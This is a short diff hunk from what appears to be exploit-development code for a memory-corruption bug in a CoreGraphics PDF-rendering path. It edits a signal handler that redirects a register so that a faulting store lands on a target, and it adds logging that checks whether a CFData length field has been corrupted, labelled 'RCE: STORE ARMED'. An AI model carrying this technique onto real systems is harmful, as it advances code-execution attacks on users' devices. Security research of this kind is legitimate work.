@@ -308,6 +308,16 @@ static void force_handler(int sig, siginfo_t *si, void *uc) {
             } else {
             u->uc_mcontext->__ss.__x[rn] = new_base;
             g_rce_redirected = 1;
+            // Measure the victim HERE, at the instant the store is about to land
+            // on g_rce_target.  The module's own check never gets to run: the
+            // CoreGraphics worker thread faults again straight afterwards and the
+            // process dies before render_pdf returns.
+            if (g_rce_cfd) {
+                AvePost([NSString stringWithFormat:@"112611 RCE: STORE ARMED -> "
+                          "CFDataGetLength(d0)=%ld (was 256; >0x1000 means the "
+                          "length field is CORRUPTED)",
+                          (long)CFDataGetLength(g_rce_cfd)]);
+            }
             g_in_h = 0;
             return;                      // re-execute: the store hits g_rce_target
             }
